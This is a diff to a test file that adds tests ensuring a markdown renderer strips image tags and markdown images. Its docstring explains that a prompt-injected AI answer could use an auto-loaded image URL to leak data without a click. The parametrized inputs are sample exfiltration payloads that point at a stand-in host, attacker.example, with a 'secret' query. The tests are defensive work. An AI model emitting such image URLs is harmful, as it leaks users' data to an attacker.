@@ -164,3 +164,26 @@ class TestRenderMarkdownCost:
         assert large / small < self._MAX_RATIO, (
             f"{count}x -> {count * self._GROWTH}x took {small:.4f}s -> {large:.4f}s"
         )
+
+
+class TestImagesAreNotRendered:
+    """An image URL is fetched as soon as the page opens, so a prompt-injected
+    answer must not be able to place one at all (zero-click leak)."""
+
+    @pytest.mark.parametrize(
+        "text",
+        [
+            '<img src="https://attacker.example/p.png?d=secret" alt="x">',
+            '<img src="//attacker.example/p.png">',
+            "![x](https://attacker.example/p.png?d=secret)",
+        ],
+    )
+    def test_image_is_removed(self, text):
+        result = render_markdown(text)
+        assert "<img" not in result
+        assert "attacker.example" not in result
+
+    def test_off_origin_link_is_kept(self):
+        # A link needs a click, so it is not a zero-click channel.
+        result = render_markdown("[資料](https://example.com/doc)")
+        assert 'href="https://example.com/doc"' in result
